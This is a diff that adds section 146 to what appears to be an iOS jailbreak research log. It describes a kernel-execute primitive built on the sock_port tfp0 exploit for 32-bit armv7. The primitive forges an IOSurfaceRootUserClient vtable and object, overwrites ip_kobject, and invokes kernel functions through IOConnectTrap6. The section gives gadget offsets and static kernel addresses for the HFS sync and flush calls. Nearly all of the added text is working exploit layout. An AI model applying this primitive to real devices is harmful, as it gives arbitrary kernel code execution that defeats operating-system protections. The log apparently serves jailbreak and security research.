@@ -7187,3 +7187,42 @@ Log lines to read on the next run:
     dirty SET b0 … -> … dirty=1 minor=0 disk_atrb=…
     dirty POST flags=… dirty=0 minor=0 atrb=… (was …) disk_atrb old -> new
     (next boot) run … mark=0        <- marker survived
+
+## 146. kexec primitive implemented (offline-verified layout)
+
+sockH3lix kutil.m ported onto the sock_port tfp0 flow, armv7:
+
+    real IOSurfaceRootUserClient  -> find_port(uc, task_self_addr())
+    port_kaddr + 0x48             -> ip_kobject (kport_t, 10.x 32-bit)
+    obj                           -> vtable
+    vtable[0xE1]                  -> guard: target must start with
+                                     0x47702000 (movs r0,#0; bx lr)
+    fake vtable (0x1000 copy)     -> slot 0xE1 = kbase+0x2D0D45
+                                     (0x802D1D45: ldr r0,[r0,#0xc]; bx lr)
+    fake client (0x5c copy)       -> +0x04 refcount 100
+                                     +0x0C = fake+0x100   (trap pointer)
+                                     +0x5C __ipc 100
+    ip_kobject = fake client
+    trap at fake+0x100            -> {x0, func|1, 0}
+    IOConnectTrap6(uc, 0, x1..x6)
+
+Calls used after the mount upgrade (addresses are static; add the slide and
+set bit 0, all Thumb):
+
+    vfs_context_current   0x8011307E
+    hfs_sync              0x8117DC48   (mp, MNT_WAIT=1, ctx)
+    hfs_flush             0x8118F7CC   HFS_FLUSH_FULL=2
+                                       HFS_FLUSH_JOURNAL_META=1 (waits for IO)
+                                       HFS_FLUSH_CACHE=3 (DKIOCSYNCHRONIZE)
+
+hfs_flush source (hfs_vfsutils.c:3610): HFS_FLUSH_JOURNAL does NOT set
+JOURNAL_WAIT_FOR_IO and does no cache flush, so the userland sync() alone can
+lose the journal write across an immediate reboot.  The kexec sequence forces
+FULL, waits (JOURNAL_META), then issues the device cache barrier (CACHE).
+
+A raw volume-header probe (`vh pre/post: r/errno/sig/atrb`) around the calls
+makes the on-disk state visible before the reboot.  If the slot guard fails the
+whole kexec path is skipped and nothing is patched.
+
+The fake vtable/client mappings are leaked on purpose: mach_vm_deallocate on a
+memory-object mapping asserts in VM (report 118/119).
